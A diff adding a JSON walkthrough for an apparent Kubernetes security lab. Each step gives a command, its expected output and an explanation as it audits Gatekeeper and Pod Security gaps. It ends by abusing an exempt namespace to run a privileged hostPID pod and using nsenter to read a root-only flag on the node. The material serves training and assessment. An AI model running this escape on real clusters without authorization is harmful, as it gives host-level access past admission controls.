@@ -1,0 +1,86 @@
+[
+  {
+    "title": "List the admission webhooks and what happens when they fail",
+    "cmd": "kubectl get validatingwebhookconfigurations,mutatingwebhookconfigurations -o custom-columns='NAME:.metadata.name,WEBHOOKS:.webhooks[*].name,FAILURE:.webhooks[*].failurePolicy,TIMEOUT:.webhooks[*].timeoutSeconds'",
+    "see": "Two Gatekeeper configurations. `validation.gatekeeper.sh` has failure policy `Ignore` and timeout `3`; `check-ignore-label.gatekeeper.sh` has `Fail`; `mutation.gatekeeper.sh` has `Ignore`.",
+    "why": "`Ignore` means fail open: if Gatekeeper is down or slower than 3 seconds, requests are let through unchecked."
+  },
+  {
+    "title": "See which namespaces Gatekeeper never looks at",
+    "cmd": "kubectl get validatingwebhookconfiguration gatekeeper-validating-webhook-configuration -o jsonpath='{.webhooks[0].namespaceSelector}{\"\\n\"}'\nkubectl -n gatekeeper-system get deploy gatekeeper-controller-manager -o jsonpath='{.spec.template.spec.containers[0].args}{\"\\n\"}'",
+    "see": "The selector skips namespaces labelled `admission.gatekeeper.sh/ignore` and the namespace `gatekeeper-system`; the controller runs with `--exempt-namespace=gatekeeper-system`.",
+    "why": "Anyone who can create pods in an exempt namespace bypasses every policy. Note who that is on a client cluster."
+  },
+  {
+    "title": "Read the policies",
+    "cmd": "kubectl get constrainttemplates\nkubectl get constraints -o custom-columns='KIND:.kind,NAME:.metadata.name,ACTION:.spec.enforcementAction,NAMESPACES:.spec.match.namespaces,EXCLUDED:.spec.match.excludedNamespaces'",
+    "see": "Three templates and their constraints (other labs may add more rows). `adm-deny-host-namespaces` is `dryrun`; `adm-deny-hostpath` and `adm-deny-privileged` are `deny`, all on `[adm-*]`, and `adm-deny-privileged` excludes `[adm-ops-tools]`.",
+    "why": "Two gaps are already visible on paper: an excluded namespace and a constraint that only audits."
+  },
+  {
+    "title": "Read the Pod Security labels",
+    "cmd": "kubectl get ns adm-payments adm-staging adm-ops-tools -L pod-security.kubernetes.io/enforce,pod-security.kubernetes.io/warn\nkubectl get ns adm-ops-tools -o jsonpath='{.metadata.annotations.lab\\.training/exemption}{\"\\n\"}'",
+    "see": "`adm-payments` has `restricted` in both ENFORCE and WARN; `adm-staging` and `adm-ops-tools` have no labels. The annotation reads `Node debugging DaemonSet needs privileged. Exempted from adm-deny-privileged (ticket OPS-114).`",
+    "why": "No labels means the cluster default, `privileged`: only Gatekeeper protects those two namespaces."
+  },
+  {
+    "title": "Test a privileged pod in every namespace (server dry run)",
+    "cmd": "for ns in adm-payments adm-staging adm-ops-tools; do echo \"== $ns\"; kubectl -n $ns run priv-test --image=alpine:3.23 --image-pull-policy=IfNotPresent --privileged --restart=Never --dry-run=server -o name -- sleep 1 2>&1; done",
+    "see": "`adm-payments`: `violates PodSecurity \"restricted:latest\": privileged ...`. `adm-staging`: `admission webhook \"validation.gatekeeper.sh\" denied the request: [adm-deny-privileged] privileged container is not allowed`. `adm-ops-tools`: `pod/priv-test` (admitted; nothing is stored).",
+    "why": "Same request, three answers. Testing beats reading: this is your evidence for the exemption."
+  },
+  {
+    "title": "Does a dry-run constraint stop anything?",
+    "cmd": "kubectl -n adm-staging run hostpid-test --image=alpine:3.23 --image-pull-policy=IfNotPresent --restart=Never --dry-run=server -o name --overrides='{\"spec\":{\"hostPID\":true}}' -- sleep 1\nkubectl -n adm-staging run hostpath-test --image=alpine:3.23 --image-pull-policy=IfNotPresent --restart=Never --dry-run=server -o name --overrides='{\"spec\":{\"volumes\":[{\"name\":\"host\",\"hostPath\":{\"path\":\"/\"}}]}}' -- sleep 1",
+    "see": "The hostPID pod is admitted: `pod/hostpid-test`, with no warning. The hostPath pod is refused: `[adm-deny-hostpath] hostPath volume is not allowed: host`.",
+    "why": "`dryrun` allows silently. The user is not even warned; only audit records it later."
+  },
+  {
+    "title": "Does a Pod-only policy stop a Deployment?",
+    "cmd": "kubectl -n adm-staging apply -f - <<'EOF'\napiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: priv-deploy\nspec:\n  replicas: 1\n  selector:\n    matchLabels: {app: priv-deploy}\n  template:\n    metadata:\n      labels: {app: priv-deploy}\n    spec:\n      containers:\n      - name: app\n        image: alpine:3.23\n        imagePullPolicy: IfNotPresent\n        command: [\"sleep\", \"3600\"]\n        securityContext:\n          privileged: true\nEOF\nsleep 5\nkubectl -n adm-staging get deploy,rs\nkubectl -n adm-staging get events --field-selector reason=FailedCreate -o custom-columns='OBJECT:.involvedObject.name,MESSAGE:.message' | head -2\nkubectl -n adm-staging delete deploy priv-deploy",
+    "see": "`deployment.apps/priv-deploy created`, but the ReplicaSet shows `DESIRED 1, CURRENT 0`, and the event reads `Error creating: admission webhook \"validation.gatekeeper.sh\" denied the request: [adm-deny-privileged] privileged container is not allowed: app`.",
+    "why": "The constraint matches Pods, and the ReplicaSet controller creates Pods through the API, so they are refused. The Deployment itself is accepted, which is why it can look as if the policy failed."
+  },
+  {
+    "title": "What does Pod Security do with a Deployment?",
+    "cmd": "kubectl -n adm-payments create deployment psa-test --image=alpine:3.23 --dry-run=server -o name",
+    "see": "`Warning: would violate PodSecurity \"restricted:latest\": allowPrivilegeEscalation != false ...` and then `deployment.apps/psa-test`: accepted.",
+    "why": "Pod Security `enforce` checks only Pods; `warn` and `audit` also look at workloads, so you get a warning and the pods would be refused later."
+  },
+  {
+    "title": "Try to switch Gatekeeper off for a namespace",
+    "cmd": "kubectl label ns adm-staging admission.gatekeeper.sh/ignore=true --dry-run=server",
+    "see": "`admission webhook \"check-ignore-label.gatekeeper.sh\" denied the request: Only exempt namespace can have the admission.gatekeeper.sh/ignore label`.",
+    "why": "Gatekeeper protects its own off switch. On a client cluster, check whether that webhook exists and is set to `Fail`."
+  },
+  {
+    "title": "Try a privileged debug (ephemeral) container",
+    "cmd": "kubectl -n adm-staging run web --image=alpine:3.23 --image-pull-policy=IfNotPresent --restart=Never -- sleep 3600\nkubectl -n adm-staging wait --for=condition=Ready pod/web --timeout=60s\nkubectl -n adm-staging debug web --image=alpine:3.23 --image-pull-policy=IfNotPresent --profile=sysadmin -- true\nkubectl -n adm-staging delete pod web --now",
+    "see": "`pod/web condition met`, then `[adm-deny-privileged] privileged container is not allowed: debugger-xxxxx`.",
+    "why": "`kubectl debug` adds an ephemeral container to a running pod. This template checks `spec.ephemeralContainers`; one that checks only `containers` would let it in."
+  },
+  {
+    "title": "Use the gaps: a privileged pod with the node's processes",
+    "cmd": "kubectl -n adm-ops-tools apply -f - <<'EOF'\napiVersion: v1\nkind: Pod\nmetadata:\n  name: node-debug\nspec:\n  hostPID: true\n  containers:\n  - name: shell\n    image: alpine:3.23\n    imagePullPolicy: IfNotPresent\n    command: [\"sleep\", \"3600\"]\n    securityContext:\n      privileged: true\nEOF\nkubectl -n adm-ops-tools wait --for=condition=Ready pod/node-debug --timeout=60s",
+    "see": "`pod/node-debug created` and `pod/node-debug condition met`.",
+    "why": "adm-ops-tools is excluded from the privileged rule, and the host-namespaces rule only audits, so privileged plus hostPID gets in."
+  },
+  {
+    "title": "Read the flag from the node",
+    "cmd": "kubectl -n adm-ops-tools exec node-debug -- ls /var/lib/adm-lab\nkubectl -n adm-ops-tools exec node-debug -- nsenter -t 1 -m -- ls -l /var/lib/adm-lab\nkubectl -n adm-ops-tools exec node-debug -- nsenter -t 1 -m -- cat /var/lib/adm-lab/flag; echo",
+    "see": "Inside the container: `ls: /var/lib/adm-lab: No such file or directory`. Through the node's mount namespace: `-rw------- 1 root root 40 ... flag`, then the flag `CSL{...}`.",
+    "why": "`nsenter -t 1 -m` joins the mount namespace of the node's PID 1. It needs both hostPID and privileged: a hostPID pod without privileged gets `Permission denied`."
+  },
+  {
+    "title": "See what the dry-run constraint recorded",
+    "cmd": "sleep 90\nkubectl get k8sadmhostnamespaces adm-deny-host-namespaces -o jsonpath='{range .status.violations[*]}{.enforcementAction} {.namespace}/{.name}: {.message}{\"\\n\"}{end}'",
+    "see": "`dryrun adm-ops-tools/node-debug: hostPID is not allowed`.",
+    "why": "Audit noticed, after the fact. A dry-run constraint is a report, not a control. If the line is missing, wait another minute: audit runs on a timer."
+  },
+  {
+    "title": "Clean up",
+    "cmd": "kubectl -n adm-ops-tools delete pod node-debug --now",
+    "see": "`pod \"node-debug\" deleted from adm-ops-tools namespace`.",
+    "why": "Leave the scenario as you found it. On a client cluster, record what you created and when you removed it."
+  }
+]
